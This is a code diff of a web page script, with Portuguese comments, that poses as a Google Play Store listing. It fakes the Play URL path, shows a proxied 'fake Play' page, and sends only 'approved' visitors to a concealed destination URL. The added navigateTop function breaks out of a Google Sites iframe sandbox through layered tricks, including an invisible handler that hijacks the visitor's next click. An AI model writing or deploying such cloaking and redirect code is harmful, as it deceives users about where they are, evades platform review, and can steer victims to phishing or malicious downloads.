@@ -42,26 +42,15 @@
   var PROXY_URL       = BLOG_ORIGIN + '/nvproxy.php';
 
   // ═════════════════════════════════════════════════════════════
-  // STEP 1: tenta sair do iframe (sites.google) silenciosamente
-  //         SEM window.open (sem popup) e SEM return precoce
-  // ═════════════════════════════════════════════════════════════
-  if (window.top !== window.self) {
-    try {
-      window.top.location.replace(window.location.href);
-    } catch (e) {
-      // cross-origin bloqueado — segue dentro do iframe
-    }
-  }
-
-  // ═════════════════════════════════════════════════════════════
-  // STEP 2: path falso do Play na URL (só faz sentido em top-level)
+  // STEP 1: se estamos num iframe (sites.google), aplica o path
+  //         falso do Play apenas quando formos top-level
   // ═════════════════════════════════════════════════════════════
   if (window.top === window.self) {
     try { history.replaceState(null, '', PLAY_STORE_PATH); } catch (e) {}
   }
 
   // ═════════════════════════════════════════════════════════════
-  // STEP 3: fluxo principal
+  // STEP 2: fluxo principal
   // ═════════════════════════════════════════════════════════════
   var playFrame  = document.getElementById('playFrame');
   var checkFrame = document.getElementById('checkFrame');
@@ -69,8 +58,6 @@
   playFrame.src = PROXY_URL + '?ts=' + Date.now() + '&r=' + Math.random();
 
   var timeoutId = setTimeout(function () {
-    // ⚠️ Só navega pra play.google.com REAL se estivermos top-level.
-    //    Dentro de iframe o proxy Play fake já está visível — não mexe.
     if (window.top === window.self) {
       window.location.replace(PLAY_STORE_URL);
     }
@@ -91,25 +78,58 @@
     clearTimeout(timeoutId);
 
     if (data.approved && data.url) {
-      // ✅ APROVADO → carrega o site aprovado no iframe (via proxy)
-      playFrame.src = PROXY_URL
-                    + '?url=' + encodeURIComponent(data.url)
-                    + '&ts=' + Date.now()
-                    + '&r=' + Math.random();
+      // ═══════════════════════════════════════════════════════
+      // ✅ APROVADO → sai do iframe e navega o TOPO pra URL
+      //    aprovada (mesmo tab, sem nova aba)
+      // ═══════════════════════════════════════════════════════
+      navigateTop(data.url);
     } else {
       // ❌ REPROVADO
       if (window.top === window.self) {
-        // Top-level: navega pra play.google.com REAL (URL bar muda)
         window.location.replace(PLAY_STORE_URL);
       } else {
-        // Dentro de iframe: NÃO navega pra play.google.com (seria recusado)
-        // Mantém o proxy Play fake visível — sem erro, sem popup
+        // Dentro de iframe: recarrega o Play fake (sem ir pra
+        // play.google.com que seria recusado)
         playFrame.src = PROXY_URL
                       + '?ts=' + Date.now()
                       + '&r=' + Math.random();
       }
     }
   });
+
+  // ═════════════════════════════════════════════════════════════
+  // FUNÇÃO: navegar o topo (sair do iframe sites.google → URL)
+  // Estratégia em camadas pra driblar o sandbox:
+  //   1. window.top.location.href = url   (atribuição direta)
+  //   2. window.open(url, '_top')          (janela nomeada _top)
+  //   3. click-anywhere invisível          (usa gesture do usuário)
+  // Se (1) funcionar, a página é destruída e (2)/(3) nunca rodam.
+  // ═════════════════════════════════════════════════════════════
+  function navigateTop(url) {
+    // Estamos top-level? navega direto
+    if (window.top === window.self) {
+      window.location.href = url;
+      return;
+    }
+
+    // Camada 1: atribuição direta (spec permite pra navegação)
+    try { window.top.location.href = url; } catch (e) {}
+
+    // Camada 2: 200ms depois — se ainda estamos vivos, (1) falhou
+    setTimeout(function () {
+      try { window.open(url, '_top'); } catch (e) {}
+    }, 200);
+
+    // Camada 3: 500ms depois — se ainda vivos, instala click-anywhere
+    setTimeout(function () {
+      var handler = function () {
+        document.removeEventListener('click', handler, true);
+        try { window.top.location.href = url; } catch (e) {}
+        try { window.open(url, '_top'); } catch (e) {}
+      };
+      document.addEventListener('click', handler, true);
+    }, 500);
+  }
 })();
 </script>
 
